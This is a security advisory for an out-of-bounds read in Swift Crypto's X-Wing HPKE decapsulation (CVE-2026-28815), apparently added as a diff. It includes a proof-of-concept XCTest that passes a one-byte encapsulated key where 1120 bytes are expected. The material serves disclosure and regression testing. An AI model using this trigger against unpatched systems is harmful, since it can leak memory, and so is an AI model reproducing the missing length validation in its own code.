@@ -1,0 +1,65 @@
+Swift Crypto: X-Wing HPKE Decapsulation Accepts Malformed Ciphertext Length
+
+Impact: A remote attacker may be able to leak memory
+Description: An out-of-bounds read was addressed with improved input validation.
+CVE-2026-28815: Cantina
+
+We would like to thank Cantina for providing a detailed report. A portion of their report is provided below.
+
+### Summary
+
+The X-Wing decapsulation path accepts attacker-controlled encapsulated ciphertext without enforcing the required fixed ciphertext length. The decapsulation call is forwarded into a C API, which expects a compile-time fixed-size ciphertext buffer of 1120 bytes. This creates an FFI memory-safety boundary issue when a shorter `Data` value is passed in, because the C code may read beyond the Swift buffer.
+
+The issue is reachable through initialization of an `HPKE.Recipient`, which decapsulates the provided `encapsulatedKey` during construction. A malformed `encapsulatedKey` can therefore trigger undefined behavior instead of a safe length-validation error.
+
+### Proof-of-concept
+
+```swift
+//===----------------------------------------------------------------------===//
+//
+// PoC for X-Wing malformed ciphertext-length decapsulation:
+// X-Wing decapsulation accepts malformed ciphertext length and forwards it to C.
+//
+// This test is intentionally unsafe and is expected to crash (or trip ASan)
+// on vulnerable builds when run.
+//
+//===----------------------------------------------------------------------===//
+
+#if canImport(FoundationEssentials)
+import FoundationEssentials
+#else
+import Foundation
+#endif
+import XCTest
+
+#if CRYPTO_IN_SWIFTPM && !CRYPTO_IN_SWIFTPM_FORCE_BUILD_API
+// Skip tests that require @testable imports of CryptoKit.
+#else
+#if !CRYPTO_IN_SWIFTPM_FORCE_BUILD_API
+@testable import CryptoKit
+#else
+@testable import Crypto
+#endif
+
+final class XWingMalformedEncapsulationPoCTests: XCTestCase {
+    func testShortEncapsulatedKeyHPKERecipientInit() throws {
+        if #available(iOS 19.0, macOS 16.0, watchOS 12.0, tvOS 19.0, macCatalyst 19.0, *) {
+            let ciphersuite = HPKE.Ciphersuite.XWingMLKEM768X25519_SHA256_AES_GCM_256
+            let skR = try XWingMLKEM768X25519.PrivateKey.generate()
+            let malformedEncapsulatedKey = Data([0x00]) // should be 1120 bytes
+
+            // Vulnerable path: HPKE.Recipient -> skR.decapsulate(enc) -> XWING_decap(...)
+            _ = try HPKE.Recipient(
+                privateKey: skR,
+                ciphersuite: ciphersuite,
+                info: Data(),
+                encapsulatedKey: malformedEncapsulatedKey
+            )
+
+            XCTFail("Unexpectedly returned from malformed decapsulation path")
+        }
+    }
+}
+
+#endif // CRYPTO_IN_SWIFTPM
+```
